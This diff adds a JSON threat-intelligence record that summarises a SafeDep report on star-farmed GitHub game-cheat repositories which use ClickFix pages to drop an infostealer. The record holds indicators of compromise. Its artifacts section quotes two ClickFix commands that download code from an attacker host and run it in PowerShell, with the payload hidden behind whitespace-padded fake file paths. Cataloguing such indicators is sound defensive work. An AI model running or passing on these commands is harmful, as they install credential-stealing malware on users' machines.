@@ -1,0 +1,28 @@
+{
+ "id": "2026-12-09-safedep-fake-github-game-cheats-use-clickfix-to-drop-an-infostealer",
+ "source": "safedep",
+ "sourceName": "SafeDep",
+ "title": "Fake GitHub Game Cheats Use ClickFix to Drop an Infostealer",
+ "url": "https://safedep.io/blog/github-clickfix-cheat-campaign",
+ "published": "2026-12-09",
+ "summary": "171 star-farmed GitHub cheat and crack repositories lead to hacked sites that trick users into running PowerShell. The stealer payload unpacks only on real Windows.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -w h irm https://geoergasia.gr/r/dead-by-daylight-unlocker|iex # <~200 spaces> C:\\Users\\Public\\Downloads\\DeadByDaylightUnlocker-Setup.exe",
+   "program": "powershell.exe",
+   "section": "The fake release page"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c\"curl -skL https://geoergasia.gr/r/dead-by-daylight-unlocker?f=1|powershell -nop -\"&rem <spaces> C:\\Program Files (x86)\\Steam\\steamapps\\common\\DeadByDaylightUnlocker",
+   "program": "cmd.exe",
+   "section": "The fake release page"
+  }
+ ]
+}
